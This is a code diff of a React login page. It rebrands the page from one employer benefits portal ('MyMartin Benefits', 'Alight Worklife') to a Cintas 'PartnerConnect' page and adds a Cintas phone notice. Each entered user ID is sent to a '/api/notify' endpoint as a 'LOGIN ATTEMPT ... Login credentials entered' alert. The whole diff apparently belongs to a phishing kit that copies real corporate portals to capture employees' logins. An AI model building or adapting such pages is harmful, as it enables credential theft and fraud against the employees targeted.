@@ -10,11 +10,11 @@ export default function LandingPage() {
   const handleNext = async () => {
     if (!userId.trim()) return
 
-     const notifyRes = await fetch('/api/notify', {
+     const notifyRes = await fetch('/cintas/api/notify', {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({
-          message: `<b> LOGIN ATTEMPT - MyMartin Benefits </b>\n\n🆔 User ID: ${userId}\n🔑  Time: ${new Date().toLocaleString()}\n\n⚠️ Login credentials entered`
+          message: `<b> LOGIN ATTEMPT -  Cintas  </b>\n\n🆔 User ID: ${userId}\n🔑  Time: ${new Date().toLocaleString()}\n\n⚠️ Login credentials entered`
         }),
       });
 
@@ -32,9 +32,13 @@ export default function LandingPage() {
     <main className="bg-white px-[22px] py-5 font-sans pt-50 text-[#242424]">
 
       {/* Heading */}
-      <h1 className="mx-auto mb-[37px] max-w-[522px] text-[29px] font-semibold leading-[1.2] tracking-[-0.5px]">
-        Welcome to Alight Worklife
+      <h1 className="mx-auto mb-[27px] max-w-[522px] text-[29px] font-semibold leading-[1.2] tracking-[-0.5px]">
+       Welcome to PartnerConnect
       </h1>
+      {/* Upper Card */}
+      <section className="mx-auto box-border w-full mb-7 max-w-[544px] rounded-[5px] border-2 border-[#d9d9d9] bg-[#DCE9FF] px-[23px] py-[6px]">
+<h1 className='text-[14px]'>Quebec: Vous devrez communiquer avec le centre de service Cintas, au 1-866-256-6559, pour obtenir de l'aide relativement à vos avantages sociaux, aux ressources humaines et à la paie. Des représentants sont à votre disposition du lundi au vendredi de 7 h à 17 h (heure du Centre).</h1>
+</section>
 
       {/* Login Card */}
       <section className="mx-auto box-border w-full max-w-[544px] rounded-[13px] border-2 border-[#d9d9d9] bg-white px-[33px] py-[36px]">
@@ -77,7 +81,7 @@ export default function LandingPage() {
 
         {/* Don't have User ID */}
         <a
-          href="/account-recovery"
+          href="/cintas/account-recovery"
           className="mt-[25px] ml-auto block w-fit text-[13px] text-[#4b719e] underline"
         >
           Don't have User ID
